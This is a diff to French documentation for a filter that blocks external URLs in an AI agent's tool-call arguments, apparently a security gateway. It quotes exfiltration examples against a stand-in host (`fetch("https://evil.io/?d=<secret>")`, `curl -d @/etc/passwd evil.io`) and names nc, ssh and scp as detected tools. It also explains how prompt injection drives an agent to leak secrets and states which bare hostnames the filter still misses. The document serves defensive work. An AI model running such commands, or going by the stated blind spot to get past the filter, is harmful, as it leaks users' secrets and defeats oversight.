@@ -87,8 +87,12 @@ par `finish_reason: content_filter` (raison `tool_argument_url_not_allowed`), en
 flux ; `log` le garde et le signale, `allow` ne vérifie rien. Bloquer par défaut : la liste livrée
 est vide (aucun domaine externe), et `fetch("https://evil.io/?d=<secret>")` est le canal
 d'exfiltration d'un agent piloté par une injection. Un agent qui navigue légitimement liste ses
-domaines. Seules les URL reconnaissables sont vues (schéma, `www.`, `//hôte`, hôte suivi d'un
-chemin) : un argument qui ne contient qu'un nom d'hôte nu (`evil.io`) n'est pas reconnu.
+domaines. Sont vues les URL reconnaissables (schéma, `www.`, `//hôte`, hôte suivi d'un chemin)
+et, depuis J27, les noms d'hôte et IP nus sous une clé réseau (`{"host": "evil.io"}`,
+`smtp_host`, `endpoint`, `ip`…) ou dans une commande (`{"cmd": "curl -d @/etc/passwd
+evil.io"}`, `nc`, `ssh`, `scp`…) ; un nom d'hôte nu dans du texte libre ou sous une autre clé
+n'est pas reconnu (détail et limites : [EXPLOITATION.md](EXPLOITATION.md), « URL dans les
+arguments d'appels d'outils »).
 
 ### 2. Les outils sensibles se valident côté serveur, sans le modèle
 
